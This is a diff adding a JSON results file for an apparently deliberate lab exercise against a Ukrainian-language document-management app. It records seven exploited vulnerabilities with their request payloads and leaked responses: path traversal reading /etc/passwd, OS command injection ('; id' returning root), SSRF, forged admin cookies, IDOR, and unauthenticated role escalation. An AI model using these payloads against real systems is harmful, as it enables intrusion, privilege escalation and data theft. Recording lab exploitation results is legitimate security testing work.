@@ -1,0 +1,67 @@
+{
+  "VULN-01": {
+    "marker": "ВРАЗЛИВІСТЬ 5 (CWE-639)",
+    "name": "Горизонтальний IDOR у /document/8",
+    "request": "GET /document/8 та /api/document/8 (як kovalenko, id=2)",
+    "status_code": 200,
+    "api_status_code": 200,
+    "response_snippet": "yk_contract.txt\",\"classification\":\"confidential\",\"content\":\"CONFIDENTIAL-DOC-8-MELNYK: \\u0421\\u0438\\u043d\\u0442\\u0435\\u0442\\u0438\\u0447\\u043d\\u0438\\u0439 \\u043a\\u043e\\u043d\\u0444\\u0456\\u0434\\u0435\\u043d\\u0",
+    "exploited": true
+  },
+  "VULN-03": {
+    "marker": "ВРАЗЛИВІСТЬ 9 (CWE-22)",
+    "name": "Обхід каталогів (Path Traversal) у /download",
+    "request": "GET /download?name=../../etc/passwd",
+    "status_code": 200,
+    "auth_traversal_status": 200,
+    "own_file_status": 200,
+    "response_snippet": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:",
+    "exploited": true
+  },
+  "VULN-05": {
+    "marker": "ВРАЗЛИВІСТЬ 1 (CWE-798 / CWE-565)",
+    "name": "Підробка сесійної cookie через жорстко закодований SECRET_KEY",
+    "request": "GET /api/me з підробленою cookie (uid=1, role=admin)",
+    "status_code": 200,
+    "response_snippet": "{\"login\":\"admin\",\"role\":\"admin\",\"uid\":1}\n",
+    "exploited": true
+  },
+  "VULN-06": {
+    "marker": "ВРАЗЛИВІСТЬ 13 (CWE-862 / CWE-78)",
+    "name": "Неавторизований /admin/ping та ін'єкція команд ОС (shell=True)",
+    "request": "GET /admin/ping?host=127.0.0.1; id (без входу)",
+    "status_code": 200,
+    "admin_cmdi_status": 200,
+    "admin_ping_ok_status": 200,
+    "response_snippet": "ime 0ms\\nrtt min/avg/max/mdev = 1.123/1.123/1.123/0.000 ms\\nuid=0(root) gid=0(root) groups=0(root)\\n\"}\n",
+    "exploited": true
+  },
+  "BONUS_SSRF": {
+    "marker": "ВРАЗЛИВІСТЬ 10 (CWE-918)",
+    "name": "SSRF до внутрішньої служби internal:5001/secret",
+    "request": "GET /fetch?url=http://internal:5001/secret (як kovalenko)",
+    "status_code": 200,
+    "response_snippet": "SSRF-FLAG: internal-service-reached-2026\n",
+    "exploited": true
+  },
+  "VULN-02": {
+    "marker": "ВРАЗЛИВІСТЬ 12 (CWE-862)",
+    "name": "Відсутність контролю доступу на /admin/users та зміні ролі",
+    "request": "GET /admin/users?format=json + POST /admin/users/2/role (без входу)",
+    "status_code": 200,
+    "role_status_code": 200,
+    "response_snippet": "[{\"department\":\"IT Security\",\"email\":\"admin@docflow.local\",\"full_name\":\"\\u0410\\u0434\\u043c\\u0456\\u043d\\u0456\\u0441\\u0442\\u0440\\u0430\\u0442\\u043e\\u0440 \\u0421\\u0442\\u0435\\u043d\\u0434\\u0430\",\"id\":1,\"login\":\"admin\",\"password_hash\":\"4a141c65bdedcce9e6e9efc93dec41d3\",\"role\":\"admin\"},{\"department\":\"Engineering\",\"email\":\"kovalenko@docflow.local\",\"full_name\":\"\\u0406. \\u041a\\u043e\\u0432\\u0430\\u043b\\u0435\\u043d\\u043a\\u043e\",\"id\":2,\"login\":\"kovalenko\",\"password_hash\":\"6976c889118b5abca1cfa6e557df1e4e\",\"rol",
+    "role_response_snippet": "{\"role\":\"admin\",\"status\":\"role_updated\",\"uid\":2}\n",
+    "exploited": true
+  },
+  "VULN-04": {
+    "marker": "ВРАЗЛИВІСТЬ 8 (CWE-352)",
+    "name": "CSRF та неконтрольована зміна ролі у POST /profile",
+    "request": "POST /profile {\"role\":\"admin\"} без CSRF-токена (як melnyk)",
+    "status_code": 200,
+    "csrf_role_status": 200,
+    "me_before": "{\"login\":\"melnyk\",\"role\":\"user\",\"uid\":3}\n",
+    "me_after": "{\"login\":\"melnyk\",\"role\":\"admin\",\"uid\":3}\n",
+    "exploited": true
+  }
+}
